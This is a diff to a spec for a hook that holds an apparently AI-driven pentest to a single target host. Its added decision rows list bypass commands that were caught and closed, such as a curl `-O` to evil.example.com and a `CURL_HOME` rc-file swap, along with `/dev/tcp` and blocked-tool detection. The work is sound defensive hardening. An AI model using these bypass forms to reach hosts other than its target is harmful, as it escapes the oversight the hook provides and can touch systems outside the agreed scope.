@@ -1,6 +1,6 @@
 # target-host
 
-**Version:** v1 · **Status:** Refined · **Type:** Bug · **Project type:** CLI/Library
+**Version:** v1 · **Status:** Built · **Type:** Bug · **Project type:** CLI/Library
 
 **Shape doc:** docs/specs/strix-findings/shape.md
 **Depends on:** None
@@ -13,13 +13,13 @@ _Updated 2026-11-30 by /spec target-host._
 
 **Where we are**
 
-- Refined: scope, 5 scenarios and the technical plan, in one stop (light path).
-- A spike showed that the hook sees each proxy variable a Bash call's curl gets, so the plan stands (O5).
-- A system `/etc/wgetrc`, script files and `python3 -m` stay out (O6, O7).
+- Built: each of the 5 scenarios has a test that runs the real hook, and each passes.
+- Each S2, S3 and S4 form of the report now exits 2 from the hook.
+- The whole suite gives 5,212 passed and 6 failed. The 6 need Node, and fail the same way on `main` (O11).
 
 **Your call:** none.
 
-**Next:** `/build target-host`
+**Next:** `/review`
 
 ## Goal
 
@@ -192,6 +192,7 @@ Relies on: a hook, not the prompt, holds the pentest to one target (D28); the gu
 | `plugins/zuko/scripts/block-pentest-target.sh:94` | `host_port`: after the scheme, cut the text at the first `/`, `?` or `#`, then take the host after the last `@`. A `\` in that part goes to `block_unverifiable`. | Scenario 1 |
 | `plugins/zuko/scripts/block-pentest-target.sh:300` | `check_net(program, args, tokens)`: refuse `-L`, `--location`, `--location-trusted`, `-K`, `--config` and wget's `-e` and `--execute`, as a short group too, such as `-sL`. Check each host-like word that is not the value of an option in a new `NET_VALUES` set, also next to a URL, and the value of `--url`. Then call `proxy_reason` and `rc_file_reason`. | Scenarios 1, 2 |
 | `plugins/zuko/scripts/block-pentest-target.sh` | New `proxy_reason(tokens, args)`: a proxy name set in a token as `NAME=value`, or in `os.environ`, unless `--noproxy` or `NO_PROXY` names the target or `*`. New `rc_file_reason(program, args)`: the curl or wget rc file that exists, unless the first option is `-q` or `--no-config`. | Scenario 2 |
+| `plugins/zuko/scripts/block-pentest-target.sh` | Added in the build: `NET_VALUES` is one exact set for curl and one for wget, and httpie keeps its old rule (O8). `off_host_flag` reads a flag in a short group or as a long prefix. `bypasses_proxy` reads `--noproxy`, wget's `--no-proxy` and `NO_PROXY`. `interpreter_reads_stdin` and `INTERPRETER_VALUES` find an interpreter with no script. `RC_HOMES` refuses a command that moves the rc file (O10). | Scenarios 1 to 3 |
 | `plugins/zuko/scripts/block-pentest-target.sh:134` | `INTERPRETERS` gets a stdin check: no script word, `-`, or a script path for which `path_fd` gives an fd. `is_inline_flag` takes an attached value, such as `-e1`. | Scenario 3 |
 | `plugins/zuko/scripts/block-pentest-target.sh:321` | `scan`: refuse a token that holds `/dev/tcp/` or `/dev/udp/`. | Scenario 3 |
 | `plugins/zuko/scripts/block-pentest-target.sh:130` | `BLOCKED` adds the ten tools the user chose (O4). `OVERRIDE` adds `--proxy1.0`. | Scenarios 2, 3 |
@@ -258,6 +259,10 @@ Recorded as D210, D211, D212, D213.
 | O5 | The plan reads the session's proxy variables from the hook's own environment. Claude Code starts the hook, and the Bash tool's shell also reads your shell profile. A proxy that only the profile sets may not be in the hook's environment. | unproven | spec p3 | poc | Resolved | No, and it does not need to. The Bash tool does not run the profile. It sources a shell snapshot, and all 25 snapshots in `~/.claude/shell-snapshots` export only `PATH`, with functions, aliases and shell options. On 2026-11-30, the variable names of a Bash call differed from those of the Claude Code process only by the `CLAUDE_*` names that Claude Code adds. So a curl in a Bash call gets the same proxy variables as the hook. The plan stands. 2026-11-30 |
 | O6 | wget also reads a system `/etc/wgetrc`, which exists on most Linux hosts. Counting it would block each wget that has no `--no-config`. The release step uses curl only. | flag | spec p3 | user | Accepted risk | Leave it out. A proxy line there is root's setting, and the release step never runs wget. 2026-11-30 |
 | O7 | A script file and `python3 -m module` can reach any host, because the guard reads only the command text. This matches how the guard treats `bash script.sh` today. | flag | spec p3 | user | Accepted risk | Keep them out. The guard judges text, not files, as it does for shells (D194), and the release step runs no python in the live window. 2026-11-30 |
+| O8 | The plan named one `NET_VALUES` set for curl and wget. Some letters take a value in one tool only: curl's `-O` and `-a`, and wget's `-c`, take none. With one set, `curl http://127.0.0.1:5000/ -O http://evil.example.com/x` passed, because the second URL was read as the value of `-O`. httpie's items, such as `Accept:x`, read as hosts next to a URL. | flag | build | user | Decided alone | Chose: one exact set for each tool, with a test for the `-O` and `-c` forms, and httpie keeps the old rule that reads a bare host only when the call has no URL. Other: one shared set. Undo: none; one shared set lets a host pass. 2026-11-30 |
+| O9 | The plan did not name wget's `-i` and `--input-file`, which read the URLs from a file, or curl's `--doh-url`, which sends each DNS query to another host. Both take a request off the target. | flag | build | user | Decided alone | Chose: refuse `-i` and `--input-file` with the other off-host flags, and add `--doh-url` to the override list, each with a test. Other: leave them for a later slice. Undo: drop them from `OFF_HOST` and `OVERRIDE` in `block-pentest-target.sh`. 2026-11-30 |
+| O10 | The final probe found that `CURL_HOME=/tmp/e curl http://127.0.0.1:5000/` passed. The rc-file check read only the session's environment, and the same command can write `/tmp/e/.curlrc` first. | flag | build | user | Decided alone | Chose: a command that sets `CURL_HOME`, `XDG_CONFIG_HOME`, `HOME`, `USERPROFILE` or `APPDATA` for curl, or `WGETRC` or `HOME` for wget, needs `-q` or `--no-config`. Other: check only whether the moved file exists when the hook runs, which misses a file the command writes. Undo: `git revert e0f7e00`. 2026-11-30 |
+| O11 | The whole suite gives 6 failures: `test-e2e-chrome-lookup.sh` (3), `test-e2e-node-lookup.sh` (2) and `test-e2e-rendered-drift.sh` (1). Each says "node: command not found". | flag | build | user | Decided alone | Chose: leave them. Node is not installed on this machine, and `main` at `3acdb32` fails the same 6 in the same way. Other: install Node and run them again. Undo: none needed. 2026-11-30 |
 
 ## Glossary
 
